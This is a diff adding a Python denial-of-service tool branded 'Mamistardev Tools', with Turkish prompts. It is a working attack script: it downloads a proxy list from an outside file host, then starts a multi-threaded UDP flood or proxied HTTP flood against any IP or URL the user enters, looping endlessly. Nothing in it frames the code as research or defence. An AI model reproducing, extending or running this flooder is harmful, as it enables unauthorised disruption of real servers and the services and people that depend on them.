@@ -1,0 +1,178 @@
+import socket
+import threading
+import random
+import time
+import os
+import sys
+import urllib.request
+import urllib.error
+import zipfile
+import io
+
+if os.name == 'nt':
+    os.system('color')
+    os.system('cls')
+else:
+    os.system('clear')
+
+RED = '\033[91m'
+GREEN = '\033[92m'
+RESET = '\033[0m'
+
+BANNER = f"""{RED}
+██████╗  ██████╗ ███████╗
+██╔══██╗██╔═══██╗██╔════╝
+██║  ██║██║   ██║███████╗
+██║  ██║██║   ██║╚════██║
+██████╔╝╚██████╔╝███████║
+╚═════╝  ╚═════╝ ╚══════╝
+    Mamistardev Tools
+{RESET}"""
+
+def fetch_proxies():
+    url = "https://files.catbox.moe/ffpzk1.zip"
+    print(f"{RED}[*] Proxy listesi indiriliyor...{RESET}")
+    try:
+        req = urllib.request.Request(url, headers={'User-Agent': 'Mozilla/5.0'})
+        with urllib.request.urlopen(req, timeout=15) as response:
+            zip_data = response.read()
+            
+        with zipfile.ZipFile(io.BytesIO(zip_data)) as zf:
+            file_names = zf.namelist()
+            txt_files = [f for f in file_names if f.endswith('.txt')]
+            target_file = txt_files[0] if txt_files else file_names[0]
+            content = zf.read(target_file).decode('utf-8', errors='ignore')
+            
+            proxies = []
+            for line in content.split('\n'):
+                line = line.strip()
+                if line and ":" in line:
+                    proxies.append(line)
+            
+            return proxies
+    except Exception:
+        return []
+
+def udp_flood(ip, port):
+    try:
+        s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+        s.settimeout(1)
+        while True:
+            try:
+                s.sendto(os.urandom(1024), (ip, int(port)))
+                print(f"{GREEN}[+] Saldırı başarılı{RESET}")
+                time.sleep(0.5)
+            except Exception:
+                print(f"{RED}[-] Saldırı Yapılamadı{RESET}")
+                time.sleep(0.5)
+    except Exception:
+        pass
+
+def http_flood(url, proxy):
+    proxy_handler = urllib.request.ProxyHandler({'http': f'http://{proxy}', 'https': f'http://{proxy}'})
+    opener = urllib.request.build_opener(proxy_handler)
+    opener.addheaders = [('User-Agent', 'Mozilla/5.0')]
+    
+    while True:
+        try:
+            opener.open(url, timeout=2)
+            print(f"{GREEN}[+] Saldırı başarılı{RESET}")
+            time.sleep(0.5)
+        except Exception:
+            print(f"{RED}[-] Saldırı Yapılamadı{RESET}")
+            time.sleep(0.5)
+
+def start_attack(mode, target, port, proxies, threads):
+    print(f"\n{RED}[*] Saldiri baslatiliyor: {target}:{port} ({mode}){RESET}")
+    print(f"{RED}[*] Durdurmak icin CTRL+C yapin.{RESET}\n")
+    
+    def worker(proxy):
+        if mode == "UDP":
+            udp_flood(target, port)
+        else:
+            url = target if target.startswith("http") else f"http://{target}"
+            http_flood(url, proxy)
+
+    thread_list = []
+    for i in range(threads):
+        proxy = random.choice(proxies) if proxies else None
+        t = threading.Thread(target=worker, args=(proxy,))
+        t.daemon = True
+        t.start()
+        thread_list.append(t)
+
+    try:
+        while True:
+            time.sleep(1)
+    except KeyboardInterrupt:
+        print(f"\n{RED}[*] Saldiri durduruldu.{RESET}")
+        sys.exit()
+
+def main():
+    while True:
+        os.system('cls' if os.name == 'nt' else 'clear')
+        print(BANNER)
+        
+        proxies = fetch_proxies()
+        if not proxies:
+            print(f"{RED}[!] Proxy listesi yuklenemedi. Yeniden deneniyor...{RESET}")
+            time.sleep(2)
+            continue
+        
+        print(f"{RED}[+] {len(proxies)} proxy yüklendi.{RESET}")
+
+        try:
+            print("\n(1) UDP Flood")
+            print("(2) HTTP Flood")
+            print("(3) Cikis")
+            
+            secim = input("\nSecim yapin: ").strip()
+            
+            if secim == "3":
+                print(f"{RED}[*] Cikis yapiliyor...{RESET}")
+                sys.exit()
+            elif secim == "1":
+                mode = "UDP"
+            elif secim == "2":
+                mode = "HTTP"
+            else:
+                print(f"{RED}[!] Gecersiz secim. Yeniden baslatiliyor...{RESET}")
+                time.sleep(1)
+                continue
+
+            target = input("Hedef IP/URL: ").strip()
+            if not target:
+                print(f"{RED}[!] HATA İP VEYA URL GİR!{RESET}")
+                time.sleep(1)
+                continue
+
+            port_input = input("Hedef Port: ").strip()
+            port = port_input if port_input else "80"
+            
+            try:
+                int(port)
+            except ValueError:
+                print(f"{RED}[!] Gecersiz port girdisi. Yeniden baslatiliyor...{RESET}")
+                time.sleep(1)
+                continue
+
+            threads_input = input("Thread sayisi (ornek: 50): ").strip()
+            try:
+                threads = int(threads_input) if threads_input else 50
+            except ValueError:
+                print(f"{RED}[!] Gecersiz sayi girdisi. Yeniden baslatiliyor...{RESET}")
+                time.sleep(1)
+                continue
+
+            start_attack(mode, target, port, proxies, threads)
+            
+        except KeyboardInterrupt:
+            print(f"\n{RED}[*] Cikis yapiliyor...{RESET}")
+            sys.exit()
+        except Exception as e:
+            print(f"{RED}[!] Beklenmeyen bir hata olustu: {e}. Yeniden baslatiliyor...{RESET}")
+            time.sleep(1)
+            continue
+
+if __name__ == "__main__":
+    main()
